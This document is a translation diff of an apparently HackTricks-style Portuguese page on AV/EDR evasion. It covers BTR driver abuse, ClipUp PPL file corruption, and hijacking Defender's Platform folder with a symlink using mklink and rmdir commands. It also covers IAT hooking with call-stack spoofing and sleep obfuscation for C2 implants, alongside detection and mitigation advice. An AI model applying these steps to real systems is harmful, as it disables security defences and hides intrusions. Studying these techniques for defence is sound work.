-`Start=0` não é utilizável porque o BTR realiza operações de E/S de arquivos a partir de `DriverEntry`, antes que a pilha de armazenamento e o link `SystemRoot` estejam prontos. `Start=1` combinado com o grupo de alta prioridade `Boot Bus Extender` faz com que a execução ocorra na Fase 1: o NTFS está utilizável, mas muitos drivers de segurança com início no sistema e serviços EDR em modo de usuário ainda não foram inicializados. Filtros de inicialização, como `WdFilter`, talvez já estejam carregados, mas o BTR pode remover seus binários ou a configuração do serviço antes da próxima inicialização e excluir os executáveis dos serviços antes que o SCM os inicie. O ELAM não fecha essa lacuna porque o BTR é executado após a avaliação dos drivers de inicialização e possui uma assinatura válida da Microsoft.<sup>[[36]](#references)</sup>
+`Start=0` não é utilizável porque o BTR realiza E/S de arquivo em `DriverEntry` antes que a pilha de armazenamento e o link `SystemRoot` estejam prontos. `Start=1`, junto com o grupo de alta prioridade `Boot Bus Extender`, é executado na Fase 1: O NTFS está disponível, mas muitos drivers de segurança de inicialização do sistema e serviços EDR em modo de usuário ainda não foram inicializados. Filtros de inicialização, como `WdFilter`, podem já estar carregados, mas o BTR pode remover seus binários ou a configuração do serviço antes da próxima inicialização e pode excluir executáveis de serviços antes que o SCM os inicie. O ELAM não fecha essa brecha porque o BTR é executado após a avaliação dos drivers de inicialização e possui uma assinatura válida da Microsoft.<sup>[[36]](#references)</sup>
 
-Várias ações são executadas em uma única transação. O PoC acrescenta a Ação 1 para o caminho fixo `\SystemRoot\Temp\BootClean.log`: o BTR cria esse log, depois processa sua própria solicitação de exclusão e o remove antes de descarregar. Isso reduz as evidências, enquanto armazenar o feedback em `<random>.sys:<random>.dat` permite remover o driver e os dois fluxos juntos.<sup>[[36]](#references)[[37]](#references)</sup>
+Várias ações são executadas em uma única transação. A PoC antepõe a Ação 1 para o caminho codificado `\SystemRoot\Temp\BootClean.log`: o BTR cria esse log, depois processa sua própria solicitação de exclusão e o remove antes de descarregar. Isso reduz as evidências, enquanto colocar o feedback em `<random>.sys:<random>.dat` permite remover o driver e os dois fluxos juntos.<sup>[[36]](#references)[[37]](#references)</sup>
 
-### Correlações de detecção de alto sinal
+### <span class="translation-source-anchor" id="high-signal-detection-correlations"></span>Correlações de alta relevância para detecção
 
-Regras baseadas apenas em assinaturas e a lista de bloqueio de drivers vulneráveis da Microsoft não impedem o abuso das funcionalidades previstas do BTR. Prefira estas correlações comportamentais, distinguindo a linhagem legítima do Defender de um iniciador arbitrário.<sup>[[36]](#references)</sup>
+Regras baseadas apenas em assinatura e a lista de bloqueio de drivers vulneráveis da Microsoft não abordam o abuso da funcionalidade prevista do BTR. Prefira estas correlações comportamentais, distinguindo a linhagem legítima do Defender de um iniciador arbitrário.<sup>[[36]](#references)</sup>
 
-- **Sysmon 15:** a criação de `.sys:changelist` é universal no staging do BTR. Um ADS `.dat` anexado ao mesmo `.sys` é especialmente suspeito, pois o Defender legítimo normalmente armazena o feedback em `C:\ProgramData\Microsoft\Windows Defender\Scans\RebootActions\`.
-- **Sysmon 12/13 sem System 7045:** correlacione a criação direta de `HKLM\SYSTEM\CurrentControlSet\Services\<random>` contendo `Args=...:changelist` e `Group=Boot Bus Extender` com a ausência de um evento correspondente de instalação do SCM.
-- **Sysmon 6 -> 23:** correlacione o carregamento de um driver BTR conhecido, cuja linhagem não seja do Defender, com a exclusão posterior de arquivos atribuída a `System`/PID 4, especialmente quando se tratar de binários de segurança.
-- **Sysmon 11 -> 23:** gere um alerta para a criação e exclusão rápidas de `\SystemRoot\Temp\BootClean.log` por `System`/PID 4.
-- Restrinja e audite a atribuição e habilitação de `SeLoadDriverPrivilege`; uma assinatura da Microsoft, por si só, não é suficiente para confiar quando o driver de uma ferramenta de segurança é preparado por `cmd.exe`, PowerShell ou um processo desconhecido.
+- **Sysmon 15:** a criação de `.sys:changelist` é universal no estágio do BTR. Um ADS `.dat` anexado ao mesmo `.sys` é especialmente suspeito, pois o Defender normalmente coloca o feedback em `C:\ProgramData\Microsoft\Windows Defender\Scans\RebootActions\`.
+- **Sysmon 12/13 sem System 7045:** correlacione a criação direta de `HKLM\SYSTEM\CurrentControlSet\Services\<random>` contendo `Args=...:changelist` e `Group=Boot Bus Extender` sem um evento de instalação correspondente do SCM.
+- **Sysmon 6 -> 23:** correlacione o carregamento de um driver BTR conhecido, proveniente de uma linhagem que não seja do Defender, com a exclusão subsequente de arquivos atribuída a `System`/PID 4, especialmente no caso de binários de segurança.
+- **Sysmon 11 -> 23:** gere um alerta sobre a criação e exclusão rápidas de `\SystemRoot\Temp\BootClean.log` por `System`/PID 4.
+- Restrinja e audite a atribuição/ativação de `SeLoadDriverPrivilege`; uma assinatura da Microsoft, por si só, não é suficiente para garantir confiança quando um driver de ferramenta de segurança é preparado por `cmd.exe`, PowerShell ou um processo desconhecido.
 
-## Abusando do Protected Process Light (PPL) para adulterar AV/EDR com LOLBINs
+## <span class="translation-source-anchor" id="abusing-protected-process-light-ppl-to-tamper-avedr-with-lolbins"></span>Abuso do Protected Process Light (PPL) para adulterar AV/EDR com LOLBINs
 
-O Protected Process Light (PPL) aplica uma hierarquia de assinantes e níveis, de modo que apenas processos protegidos com nível igual ou superior possam adulterar uns aos outros. Do ponto de vista ofensivo, se você puder iniciar legitimamente um binário com PPL habilitado e controlar seus argumentos, poderá transformar uma funcionalidade inofensiva (por exemplo, logging) em uma primitiva de escrita restrita, respaldada por PPL, contra diretórios protegidos usados por AV/EDR.<sup>[[16]](#references)[[17]](#references)[[18]](#references)[[19]](#references)[[20]](#references)</sup>
+O Protected Process Light (PPL) impõe uma hierarquia de assinantes/níveis, de modo que somente processos protegidos com nível igual ou superior possam adulterar uns aos outros. Do ponto de vista ofensivo, se você puder iniciar legitimamente um binário habilitado para PPL e controlar seus argumentos, poderá converter uma funcionalidade benigna (por exemplo, registro em log) em uma primitiva de gravação restrita, uma primitiva de gravação respaldada por PPL contra diretórios protegidos usados por AV/EDR.<sup>[[16]](#references)[[17]](#references)[[18]](#references)[[19]](#references)[[20]](#references)</sup>
 
 O que faz um processo ser executado como PPL
-- O EXE de destino (e todas as DLLs carregadas) precisa ter uma assinatura com um EKU compatível com PPL.
-- O processo precisa ser criado com CreateProcess usando os sinalizadores: `EXTENDED_STARTUPINFO_PRESENT | CREATE_PROTECTED_PROCESS`.
-- É necessário solicitar um nível de proteção compatível com o assinante do binário (por exemplo, `PROTECTION_LEVEL_ANTIMALWARE_LIGHT` para assinantes antimalware e `PROTECTION_LEVEL_WINDOWS` para assinantes do Windows). Níveis incorretos farão a criação falhar.
+- O EXE de destino (e quaisquer DLLs carregadas) deve ser assinado com um EKU compatível com PPL.
+- O processo deve ser criado com CreateProcess usando os sinalizadores: `EXTENDED_STARTUPINFO_PRESENT | CREATE_PROTECTED_PROCESS`.
+- Deve ser solicitado um nível de proteção compatível com o assinante do binário (por exemplo, `PROTECTION_LEVEL_ANTIMALWARE_LIGHT` para assinantes antimalware, `PROTECTION_LEVEL_WINDOWS` para assinantes do Windows). Níveis incorretos causarão falha na criação.
 
-Veja também uma introdução mais abrangente a PP/PPL e à proteção do LSASS aqui:
+Veja também uma introdução mais ampla a PP/PPL e à proteção do LSASS aqui:
 
 {{#ref}}
 stealing-credentials/credentials-protections.md
@@ -1134,21 +1134,21 @@ CreateProcessAsPPL.exe 3 <anti-malware-signed-exe> <args>
 ```
 
 Primitiva LOLBIN: ClipUp.exe
-- O binário de sistema assinado `C:\Windows\System32\ClipUp.exe` inicia uma nova instância de si mesmo e aceita um parâmetro para gravar um arquivo de log em um caminho especificado pelo chamador.
-- Quando iniciado como um processo PPL, a gravação do arquivo ocorre com suporte de PPL.
-- ClipUp não consegue interpretar caminhos que contêm espaços; use caminhos curtos 8.3 para apontar para locais normalmente protegidos.
+- O binário de sistema assinado `C:\Windows\System32\ClipUp.exe` inicia uma instância de si mesmo e aceita um parâmetro para gravar um arquivo de log em um caminho especificado pelo chamador.
+- Quando iniciado como um processo PPL, a gravação do arquivo ocorre com a proteção PPL.
+- O ClipUp não consegue analisar caminhos que contenham espaços; use caminhos curtos 8.3 para apontar para locais normalmente protegidos.
 
 Auxiliares para caminhos curtos 8.3
 - Listar nomes curtos: `dir /x` em cada diretório pai.
-- Obter o caminho curto no cmd: `for %A in ("C:\ProgramData\Microsoft\Windows Defender\Platform") do @echo %~sA`
+- Derivar o caminho curto no cmd: `for %A in ("C:\ProgramData\Microsoft\Windows Defender\Platform") do @echo %~sA`
 
 Cadeia de abuso (abstrata)
-1) Inicie o LOLBIN compatível com PPL (ClipUp) com `CREATE_PROTECTED_PROCESS` usando um launcher (por exemplo, CreateProcessAsPPL).
-2) Passe o argumento de caminho de log do ClipUp para forçar a criação de um arquivo em um diretório protegido do AV (por exemplo, Defender Platform). Use nomes curtos 8.3, se necessário.
-3) Se o AV normalmente mantiver o binário de destino aberto/bloqueado enquanto estiver em execução (por exemplo, MsMpEng.exe), agende a gravação na inicialização, antes de o AV iniciar, instalando um serviço de início automático que seja executado com certeza antes. Valide a ordem de inicialização com o Process Monitor (registro de inicialização).
-4) Na reinicialização, a gravação com suporte de PPL ocorre antes de o AV bloquear seus binários, corrompendo o arquivo de destino e impedindo a inicialização.
+1) Inicie o LOLBIN compatível com PPL (ClipUp) com `CREATE_PROTECTED_PROCESS` usando um iniciador (por exemplo, CreateProcessAsPPL).
+2) Passe o argumento de caminho do log do ClipUp para forçar a criação de um arquivo em um diretório protegido do AV (por exemplo, Defender Platform). Use nomes curtos 8.3, se necessário.
+3) Se o binário de destino normalmente estiver aberto/bloqueado pelo AV enquanto estiver em execução (por exemplo, MsMpEng.exe), agende a gravação na inicialização, antes de o AV iniciar, instalando um serviço de início automático que seja executado de forma confiável mais cedo. Valide a ordem de inicialização com o Process Monitor (registro de inicialização).
+4) Na reinicialização, a gravação protegida por PPL ocorre antes de o AV bloquear os binários, corrompendo o arquivo de destino e impedindo a inicialização.
 
-Exemplo de invocação (caminhos ocultados/abreviados por segurança):
+Exemplo de execução (caminhos ocultados/encurtados por segurança):
 
 ```text
 # Run ClipUp as PPL at Windows signer level (1) and point its log to a protected folder using 8.3 names
@@ -1156,36 +1156,36 @@ CreateProcessAsPPL.exe 1 C:\Windows\System32\ClipUp.exe -ppl C:\PROGRA~3\MICROS~
 ```
 
 Observações e restrições
-- Você não pode controlar o conteúdo que o ClipUp grava, apenas o local; a primitiva é adequada para corrupção, não para injeção precisa de conteúdo.
-- É necessário ter privilégios de administrador local/SYSTEM para instalar/iniciar um serviço e uma janela de reinicialização.
-- O timing é crítico: o alvo não pode estar aberto; a execução durante a inicialização evita bloqueios de arquivo.
+- Não é possível controlar o conteúdo gravado pelo ClipUp, apenas o local; essa primitiva é adequada para corrupção, não para injeção precisa de conteúdo.
+- Requer administrador local/SYSTEM para instalar/iniciar um serviço e uma janela de reinicialização.
+- O momento é crucial: o destino não pode estar aberto; a execução durante a inicialização evita bloqueios de arquivo.
 
 Detecções
-- Criação do processo `ClipUp.exe` com argumentos incomuns, especialmente quando iniciado por launchers não convencionais, durante a inicialização.
+- Criação do processo `ClipUp.exe` com argumentos incomuns, especialmente quando iniciado por processos-pai de iniciadores não convencionais, durante a inicialização ou próximo dela.
 - Novos serviços configurados para iniciar automaticamente binários suspeitos e que iniciam consistentemente antes do Defender/AV. Investigue a criação/modificação de serviços antes de falhas na inicialização do Defender.
-- Monitoramento da integridade de arquivos dos binários/diretórios Platform do Defender; criações/modificações inesperadas de arquivos por processos com sinalizadores de processo protegido.
+- Monitoramento da integridade de arquivos dos binários do Defender/dos diretórios Platform; criações/modificações inesperadas de arquivos por processos com sinalizadores de processo protegido.
 - Telemetria ETW/EDR: procure processos criados com `CREATE_PROTECTED_PROCESS` e uso anômalo de níveis PPL por binários que não sejam de AV.
 
-Mitigações
-- WDAC/Code Integrity: restrinja quais binários assinados podem ser executados como PPL e sob quais processos-pai; bloqueie a invocação do ClipUp fora de contextos legítimos.
-- Higiene de serviços: restrinja a criação/modificação de serviços de inicialização automática e monitore a manipulação da ordem de inicialização.
-- Garanta que a proteção contra adulteração do Defender e as proteções de inicialização antecipada estejam habilitadas; investigue erros de inicialização que indiquem corrupção de binários.
-- Considere desabilitar a geração de nomes curtos 8.3 em volumes que hospedam ferramentas de segurança, se isso for compatível com o seu ambiente (teste cuidadosamente).
+Medidas de mitigação
+- WDAC/Integridade de Código: restrinja quais binários assinados podem ser executados como PPL e sob quais processos pai; bloqueie a invocação de ClipUp fora de contextos legítimos.
+- Higiene de serviços: restrinja a criação/modificação de serviços de início automático e monitore a manipulação da ordem de inicialização.
+- Certifique-se de que a proteção contra adulteração do Defender e as proteções de inicialização antecipada estejam ativadas; investigue erros de inicialização que indiquem corrupção de binários.
+- Considere desativar a geração de nomes curtos 8.3 nos volumes que hospedam ferramentas de segurança, se isso for compatível com seu ambiente (teste cuidadosamente).
 
-## Adulteração do Microsoft Defender por meio de sequestro de symlink da pasta Platform Version
+## <span class="translation-source-anchor" id="tampering-microsoft-defender-via-platform-version-folder-symlink-hijack"></span>Adulteração do Microsoft Defender por meio do sequestro de symlink da pasta da versão da plataforma
 
-O Windows Defender escolhe a plataforma da qual é executado enumerando subpastas em:
+O Windows Defender escolhe a plataforma a partir da qual é executado enumerando as subpastas em:
 - `C:\ProgramData\Microsoft\Windows Defender\Platform\`
 
-Ele seleciona a subpasta com a string de versão lexicograficamente mais alta (por exemplo, `4.18.25070.5-0`) e inicia os processos do serviço Defender a partir dela (atualizando os caminhos do serviço/registro conforme necessário). Essa seleção confia nas entradas de diretório, incluindo pontos de nova análise de diretório (symlinks). Um administrador pode explorar isso para redirecionar o Defender para um caminho gravável pelo invasor e conseguir DLL sideloading ou interromper o serviço.<sup>[[21]](#references)[[22]](#references)</sup>
+Ele seleciona a subpasta com a string de versão lexicograficamente mais alta (por exemplo, `4.18.25070.5-0`) e, em seguida, inicia os processos do serviço Defender a partir dela (atualizando os caminhos do serviço/Registro conforme necessário). Essa seleção confia nas entradas de diretório, incluindo pontos de nova análise de diretório (symlinks). Um administrador pode explorar isso para redirecionar o Defender para um caminho gravável pelo invasor e conseguir carregamento lateral de DLLs ou interromper o serviço.<sup>[[21]](#references)[[22]](#references)</sup>
 
 Pré-requisitos
 - Administrador local (necessário para criar diretórios/symlinks na pasta Platform)
-- Capacidade de reiniciar ou acionar uma nova seleção da plataforma Defender (reinicialização do serviço durante a inicialização)
-- São necessárias apenas ferramentas integradas (`mklink`)
+- Capacidade de reiniciar o sistema ou acionar uma nova seleção da plataforma Defender (reinício do serviço na inicialização)
+- São necessárias apenas ferramentas integradas (mklink)
 
 Por que funciona
-- O Defender bloqueia gravações nas próprias pastas, mas a seleção da plataforma confia nas entradas de diretório e escolhe a versão lexicograficamente mais alta sem validar se o destino aponta para um caminho protegido/confiável.
+- O Defender bloqueia gravações em suas próprias pastas, mas sua seleção de plataforma confia nas entradas de diretório e escolhe a versão lexicograficamente mais alta sem validar se o destino resolve para um caminho protegido/confiável.
 
 Passo a passo (exemplo)
 1) Prepare um clone gravável da pasta da plataforma atual, por exemplo, `C:\TMP\AV`:
@@ -1194,11 +1194,11 @@ set SRC="C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.25070.5-0"
 set DST="C:\TMP\AV"
 robocopy %SRC% %DST% /MIR
 ```
-2) Crie um link simbólico de diretório de versão superior dentro de Platform apontando para sua pasta:
+2) Crie um symlink de diretório com uma versão superior dentro de Platform, apontando para sua pasta:
 ```cmd
 mklink /D "C:\ProgramData\Microsoft\Windows Defender\Platform\5.18.25070.5-0" "C:\TMP\AV"
 ```
-3) Seleção do gatilho (reinicialização recomendada):
+3) Acione a seleção (recomenda-se reiniciar o sistema):
 ```cmd
 shutdown /r /t 0
 ```
@@ -1208,36 +1208,36 @@ Get-Process MsMpEng | Select-Object Id,Path
 # or
 wmic process where name='MsMpEng.exe' get ProcessId,ExecutablePath
 ```
-Você deve observar o novo caminho do processo em `C:\TMP\AV\` e a configuração do serviço/registro refletindo esse local.
+Você deverá observar o novo caminho do processo em `C:\TMP\AV\` e a configuração do serviço/Registro refletindo essa localização.
 
 Opções pós-exploração
-- DLL sideloading/execução de código: Solte/substitua DLLs que o Defender carrega do diretório do aplicativo para executar código nos processos do Defender. Consulte a seção acima: [DLL Sideloading & Proxying](#dll-sideloading--proxying).
-- Encerramento/negação do serviço: Remova o symlink da versão para que, na próxima inicialização, o caminho configurado não seja resolvido e o Defender não consiga iniciar:
+- Carregamento lateral de DLL/execução de código: solte/substitua DLLs que o Defender carrega do diretório do aplicativo para executar código nos processos do Defender. Consulte a seção acima: [Carregamento lateral e proxy de DLL](#dll-sideloading--proxying).
+- Encerramento/negação do serviço: remova o link simbólico da versão para que, na próxima inicialização, o caminho configurado não seja resolvido e o Defender não consiga iniciar:
 ```cmd
 rmdir "C:\ProgramData\Microsoft\Windows Defender\Platform\5.18.25070.5-0"
 ```
 
 > [!TIP]
-> Observe que essa técnica não fornece escalonamento de privilégios por si só; ela requer direitos de administrador.
+> Observe que esta técnica não proporciona escalonamento de privilégios por si só; ela requer direitos de administrador.
 
-## API/IAT Hooking + Call-Stack Spoofing with PIC (Crystal Kit-style)
+## <span class="translation-source-anchor" id="apiiat-hooking--call-stack-spoofing-with-pic-crystal-kit-style"></span>Hooking de API/IAT + falsificação da pilha de chamadas com PIC (no estilo Crystal Kit)
 
-As equipes red team podem transferir a evasão em tempo de execução do implante C2 para o próprio módulo de destino, fazendo hooking da Import Address Table (IAT) e encaminhando APIs selecionadas por meio de código position-independent (PIC) controlado pelo atacante. Isso generaliza a evasão para além da pequena superfície de APIs exposta por muitos kits (por exemplo, CreateProcessA) e estende as mesmas proteções a BOFs e DLLs de post-exploitation.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
+As equipes vermelhas podem transferir a evasão em tempo de execução do implante C2 para o próprio módulo de destino, interceptando sua Tabela de Endereços de Importação (IAT) e encaminhando APIs selecionadas por meio de código independente de posição (PIC) controlado pelo atacante. Isso generaliza a evasão para além da pequena superfície de APIs oferecida por muitos kits (por exemplo, CreateProcessA) e estende as mesmas proteções a BOFs e DLLs de pós-exploração.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
 
 Abordagem de alto nível
-- Prepare um blob PIC junto ao módulo de destino usando um reflective loader (anexado ao início ou como módulo complementar). O PIC deve ser autocontido e position-independent.
-- Quando a DLL do host for carregada, percorra seu IMAGE_IMPORT_DESCRIPTOR e altere as entradas da IAT das importações desejadas (por exemplo, CreateProcessA/W, CreateThread, LoadLibraryA/W, VirtualAlloc) para apontar para wrappers PIC enxutos.
-- Cada wrapper PIC executa evasões antes de fazer tail-call para o endereço da API real. As evasões típicas incluem:
-  - Mascarar/desmascarar a memória ao redor da chamada (por exemplo, criptografar regiões do beacon, RWX→RX, alterar nomes/permissões de páginas) e restaurá-la após a chamada.
-  - Call-stack spoofing: construir uma stack benigna e fazer a transição para a API de destino, para que a análise da call stack resolva para os frames esperados.<sup>[[9]](#references)</sup>
-- Para compatibilidade, exporte uma interface para que um script Aggressor (ou equivalente) possa registrar quais APIs devem receber hooking para Beacon, BOFs e DLLs de post-exploitation.
+- Prepare um blob PIC junto ao módulo de destino usando um carregador reflexivo (anexado ou auxiliar). O PIC deve ser autocontido e independente de posição.
+- Enquanto a DLL hospedeira é carregada, percorra seu IMAGE_IMPORT_DESCRIPTOR e aplique patches às entradas da IAT das importações visadas (por exemplo, CreateProcessA/W, CreateThread, LoadLibraryA/W, VirtualAlloc) para apontarem para wrappers PIC enxutos.
+- Cada wrapper PIC executa evasões antes de chamar a API real por meio de um salto final. As evasões típicas incluem:
+  - Mascarar/desmascarar a memória ao redor da chamada (por exemplo, criptografar regiões do beacon, RWX→RX, alterar nomes/permissões de páginas) e depois restaurar o estado após a chamada.
+  - Falsificação da pilha de chamadas: construa uma pilha benigna e faça a transição para a API de destino, de modo que a análise da pilha de chamadas identifique os quadros esperados.<sup>[[9]](#references)</sup>
+- Para garantir a compatibilidade, exporte uma interface para que um script Aggressor (ou equivalente) possa registrar quais APIs interceptar para Beacon, BOFs e DLLs de pós-exploração.
 
-Por que usar IAT hooking neste caso
-- Funciona com qualquer código que use a importação submetida a hooking, sem modificar o código da ferramenta nem depender do Beacon para fazer proxy de APIs específicas.
-- Abrange DLLs de post-exploitation: fazer hooking de LoadLibrary* permite interceptar carregamentos de módulos (por exemplo, System.Management.Automation.dll, clr.dll) e aplicar as mesmas técnicas de mascaramento e evasão de stack às chamadas de API desses módulos.
-- Restaura o uso confiável de comandos de post-exploitation que iniciam processos diante de detecções baseadas em call stack, envolvendo CreateProcessA/W em wrappers.
+Por que usar hooking da IAT neste caso
+- Funciona com qualquer código que use a importação interceptada, sem modificar o código da ferramenta nem depender do Beacon para intermediar APIs específicas.
+- Abrange DLLs de pós-exploração: interceptar LoadLibrary* permite capturar carregamentos de módulos (por exemplo, System.Management.Automation.dll, clr.dll) e aplicar as mesmas evasões de mascaramento/da pilha às chamadas de API deles.
+- Restabelece o uso confiável de comandos de pós-exploração que criam processos diante de detecções baseadas na pilha de chamadas, por meio de wrappers para CreateProcessA/W.
 
-Esboço mínimo de IAT hook (pseudocódigo x64 em C/C++)
+Esboço mínimo de hook da IAT (pseudocódigo em C/C++ para x64)
 ```c
 // For each IMAGE_IMPORT_DESCRIPTOR
 //  For each thunk in the IAT
@@ -1245,126 +1245,126 @@ Esboço mínimo de IAT hook (pseudocódigo x64 em C/C++)
 //       WriteProcessMemory(local): IAT[idx] = (ULONG_PTR)Pic_CreateProcessA_Wrapper;
 // Wrapper performs: mask(); stack_spoof_call(real_CreateProcessA, args...); unmask();
 ```
-Notas
-- Aplique o patch após as relocations/ASLR e antes do primeiro uso da importação. Loaders refletivos, como TitanLdr/AceLdr, demonstram o hooking durante o DllMain do módulo carregado.
-- Mantenha os wrappers pequenos e seguros para PIC; resolva a API verdadeira usando o valor original da IAT capturado antes do patch ou por meio de LdrGetProcedureAddress.
-- Use transições RW → RX para PIC e evite deixar páginas com permissões de escrita e execução.
+Observações
+- Aplique o patch após as relocações/ASLR e antes do primeiro uso da importação. Carregadores reflexivos como TitanLdr/AceLdr demonstram o hooking durante o DllMain do módulo carregado.
+- Mantenha os wrappers pequenos e compatíveis com PIC; resolva a API verdadeira usando o valor original da IAT capturado antes da aplicação do patch ou por meio de LdrGetProcedureAddress.
+- Use transições RW → RX para o PIC e evite deixar páginas graváveis e executáveis.
 
-Stub de spoofing de call stack
-- Stubs PIC no estilo Draugr constroem uma cadeia de chamadas falsa (com endereços de retorno em módulos benignos) e então transferem o controle para a API real.
-- Isso contorna detecções que esperam stacks canônicas de Beacon/BOFs ao chamar APIs sensíveis.
-- Combine com técnicas de stack cutting/stack stitching para chegar aos frames esperados antes do prólogo da API.
+Stub de falsificação da pilha de chamadas
+- Stubs PIC no estilo Draugr constroem uma cadeia de chamadas falsa (endereços de retorno em módulos benignos) e então desviam para a API real.
+- Isso contorna detecções que esperam pilhas canônicas do Beacon/BOFs ao chamar APIs sensíveis.
+- Combine com técnicas de corte de pilha/costura de pilha para chegar dentro dos quadros esperados antes do prólogo da API.
 
 Integração operacional
-- Anteponha o loader refletivo às DLLs post-ex para que o PIC e os hooks sejam inicializados automaticamente quando a DLL for carregada.
-- Use um script Aggressor para registrar as APIs-alvo, permitindo que Beacon e BOFs se beneficiem de forma transparente do mesmo caminho de evasão, sem alterações no código.
+- Anexe o carregador refletivo às DLLs pós-ex para que o PIC e os hooks sejam inicializados automaticamente quando a DLL for carregada.
+- Use um script Aggressor para registrar as APIs de destino, para que o Beacon e os BOFs se beneficiem de forma transparente do mesmo caminho de evasão, sem alterações no código.
 
-Considerações de detecção/DFIR
-- Integridade da IAT: entradas que apontam para endereços que não pertencem a uma imagem (heap/anônimos); verificação periódica dos ponteiros de importação.
-- Anomalias na stack: endereços de retorno que não pertencem a imagens carregadas; transições abruptas para PIC fora de imagens; ancestralidade inconsistente de RtlUserThreadStart.
-- Telemetria do loader: gravações na IAT dentro do processo, atividade inicial em DllMain que modifica thunks de importação, regiões RX inesperadas criadas durante o carregamento.
-- Evasão de carregamento de imagens: se houver hooking de LoadLibrary*, monitore carregamentos suspeitos de assemblies de automação/clr correlacionados a eventos de mascaramento de memória.
+Considerações sobre detecção/DFIR
+- Integridade da IAT: entradas que apontam para endereços que não pertencem a imagens (heap/anônimos); verificação periódica dos ponteiros de importação.
+- Anomalias na pilha: endereços de retorno que não pertencem a imagens carregadas; transições abruptas para PIC que não pertence a imagens; ancestralidade inconsistente de RtlUserThreadStart.
+- Telemetria do carregador: gravações na IAT dentro do processo, atividade precoce de DllMain que modifica thunks de importação, regiões RX inesperadas criadas durante o carregamento.
+- Evasão do carregamento de imagens: se estiver usando hooks em LoadLibrary*, monitore carregamentos suspeitos de assemblies de automação/clr correlacionados com eventos de mascaramento de memória.
 
-Blocos de construção e exemplos relacionados
-- Loaders refletivos que fazem patching da IAT durante o carregamento (por exemplo, TitanLdr, AceLdr)
-- Hooks de mascaramento de memória (por exemplo, simplehook) e PIC de stack cutting (stackcutting)
-- Stubs PIC de spoofing de call stack (por exemplo, Draugr)
+Componentes básicos e exemplos relacionados
+- Carregadores refletivos que aplicam patches à IAT durante o carregamento (por exemplo, TitanLdr, AceLdr)
+- Hooks de mascaramento de memória (por exemplo, simplehook) e PIC com corte de pilha (stackcutting)
+- Stubs de falsificação da pilha de chamadas do PIC (por exemplo, Draugr)
 
 
-## Hooking de IAT em tempo de importação + ofuscação de sleep (Crystal Palace/PICO)
+## <span class="translation-source-anchor" id="import-time-iat-hooking--sleep-obfuscation-crystal-palacepico"></span>Hooks da IAT no momento da importação + ofuscação do sono (Crystal Palace/PICO)
 
-### Hooks de IAT em tempo de importação por meio de um PICO residente
+### <span class="translation-source-anchor" id="import-time-iat-hooks-via-a-resident-pico"></span>Hooks da IAT no momento da importação por meio de um PICO residente
 
-Se você controla um loader refletivo, pode fazer hooking das importações **durante** `ProcessImports()` substituindo o ponteiro `GetProcAddress` do loader por um resolver personalizado que verifica os hooks primeiro:<sup>[[6]](#references)[[7]](#references)[[8]](#references)</sup>
+Se você controla um carregador refletivo, pode aplicar hooks às importações **durante** `ProcessImports()`, substituindo o ponteiro `GetProcAddress` do carregador por um resolvedor personalizado que verifica primeiro os hooks:<sup>[[6]](#references)[[7]](#references)[[8]](#references)</sup>
 
-- Crie um **PICO residente** (objeto PIC persistente) que continue existindo depois que o PIC transitório do loader liberar a si próprio.
-- Exporte uma função `setup_hooks()` que sobrescreva o resolver de importações do loader (por exemplo, `funcs.GetProcAddress = _GetProcAddress`).
-- Em `_GetProcAddress`, ignore as importações por ordinal e use uma busca de hooks baseada em hash, como `__resolve_hook(ror13hash(name))`. Se houver um hook, retorne-o; caso contrário, delegue ao `GetProcAddress` real.
-- Registre os alvos dos hooks no momento da linkagem com entradas Crystal Palace `addhook "MODULE$Func" "hook"`. O hook continua válido porque reside no PICO residente.
+- Crie um **PICO residente** (objeto PIC persistente) que permaneça ativo após o PIC transitório do carregador se liberar.
+- Exporte uma função `setup_hooks()` que substitui o resolvedor de importações do carregador (por exemplo, `funcs.GetProcAddress = _GetProcAddress`).
+- Em `_GetProcAddress`, ignore as importações por ordinal e use uma busca de hooks baseada em hash, como `__resolve_hook(ror13hash(name))`. Se houver um hook, retorne-o; caso contrário, delegue para o `GetProcAddress` real.
+- Registre os destinos dos hooks no momento da vinculação com entradas Crystal Palace `addhook "MODULE$Func" "hook"`. O hook permanece válido porque está dentro do PICO residente.
 
-Isso permite **redirecionar a IAT em tempo de importação** sem fazer patch na seção de código da DLL carregada após o carregamento.
+Isso proporciona **redirecionamento da IAT no momento da importação** , sem aplicar patches à seção de código da DLL carregada após o carregamento.
 
-### Forçar importações passíveis de hooking quando o alvo usa PEB-walking
+### <span class="translation-source-anchor" id="forcing-hookable-imports-when-the-target-uses-peb-walking"></span>Forçar importações compatíveis com hooks quando o destino usa busca na PEB
 
-Os hooks em tempo de importação só são acionados se a função estiver realmente na IAT do alvo. Se um módulo resolver APIs por meio de PEB-walk + hash (sem entrada de importação), force uma importação real para que o caminho `ProcessImports()` do loader a processe:
+Os hooks no momento da importação só são acionados se a função estiver de fato na IAT do destino. Se um módulo resolver APIs por meio de busca na PEB + hash (sem uma entrada de importação), force uma importação real para que o caminho `ProcessImports()` do carregador a detecte:
 
-- Substitua a resolução de exports por hash (por exemplo, `GetSymbolAddress(..., HASH_FUNC_WAIT_FOR_SINGLE_OBJECT)`) por uma referência direta, como `&WaitForSingleObject`.
-- O compilador gera uma entrada na IAT, permitindo a interceptação quando o loader refletivo resolve as importações.
+- Substitua a resolução de exportações por hash (por exemplo, `GetSymbolAddress(..., HASH_FUNC_WAIT_FOR_SINGLE_OBJECT)`) por uma referência direta, como `&WaitForSingleObject`.
+- O compilador emite uma entrada IAT, permitindo a interceptação quando o carregador reflexivo resolve as importações.
 
-### Ofuscação de sleep/idle no estilo Ekko sem fazer patch em `Sleep()`
+### <span class="translation-source-anchor" id="ekko-style-sleepidle-obfuscation-without-patching-sleep"></span>Ofuscação de suspensão/ociosidade no estilo Ekko sem corrigir `Sleep()`
 
-Em vez de fazer patch em `Sleep`, faça hooking das **primitivas reais de espera/IPC** usadas pelo implante (`WaitForSingleObject(Ex)`, `WaitForMultipleObjects`, `ConnectNamedPipe`). Para esperas longas, envolva a chamada em uma cadeia de ofuscação no estilo Ekko que criptografa a imagem em memória durante a ociosidade:<sup>[[31]](#references)[[27]](#references)</sup>
